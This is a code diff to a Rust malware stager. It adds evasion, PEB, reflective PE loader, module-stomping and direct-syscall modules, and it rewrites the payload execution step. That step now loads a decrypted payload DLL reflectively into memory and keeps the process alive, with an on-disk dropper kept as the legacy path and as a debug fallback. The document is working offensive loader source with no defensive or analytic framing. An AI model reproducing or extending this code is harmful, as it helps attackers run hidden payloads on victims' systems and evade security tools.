@@ -4,8 +4,7 @@ use aes_gcm::{
     Aes256Gcm, Nonce,
     aead::{Aead, KeyInit},
 };
-mod evasion;
-mod peb;
+
 // ─── Compile-time configuration (set by the builder) ───
 
 #[cfg(stager_debug)]
@@ -18,6 +17,12 @@ macro_rules! debug_print {
 macro_rules! debug_print {
     ($($arg:tt)*) => { () };
 }
+
+mod evasion;
+mod peb;
+mod pe_loader;
+mod stomper;
+mod syscalls;
 
 #[derive(Default)]
 struct StagerConfig {
@@ -454,23 +459,33 @@ fn main() {
     };
 
     // ─── Execute payload ───
-    if config.execution_method == "hollowing" {
-        debug_print!("Executing process_hollowing()...");
-        debug_print!("(Falling back to disk_dropper because standard Rust PEs crash under hollowing and memexec)");
-        if let Err(e) = crate::evasion::disk_dropper(&payload) {
-            debug_print!("disk_dropper failed: {:?}", e);
-        } else {
-            debug_print!("disk_dropper succeeded! Payload is running.");
-        }
-    } else if config.execution_method == "stomping" {
-        debug_print!("Executing module_stomping()...");
-        debug_print!("(Falling back to disk_dropper because standard Rust PEs crash under stomping and memexec)");
-        if let Err(e) = crate::evasion::disk_dropper(&payload) {
-            debug_print!("disk_dropper failed: {:?}", e);
-        } else {
-            debug_print!("disk_dropper succeeded! Payload is running.");
+    if config.execution_method == "stomping" {
+        debug_print!("Executing Reflective Loader + Module Stomping...");
+        unsafe {
+            match pe_loader::reflective_load(&payload) {
+                Ok(base) => {
+                    debug_print!("Reflective load succeeded at {:p}", base);
+                    // The DLL's DllMain has been called and the client is running
+                    // in a background thread. Keep the stager process alive.
+                    loop {
+                        evasion::custom_sleep(60000);
+                    }
+                }
+                Err(e) => {
+                    debug_print!("Reflective load failed: {}", e);
+                    // In debug mode, fall back to disk dropper
+                    #[cfg(stager_debug)]
+                    {
+                        debug_print!("Falling back to disk_dropper (debug mode)...");
+                        if let Err(e2) = crate::evasion::disk_dropper(&payload) {
+                            debug_print!("disk_dropper also failed: {:?}", e2);
+                        }
+                    }
+                }
+            }
         }
     } else {
+        // Legacy: disk_dropper for "dropper" method
         debug_print!("Executing payload via disk_dropper...");
         if let Err(e) = crate::evasion::disk_dropper(&payload) {
             debug_print!("disk_dropper failed: {:?}", e);
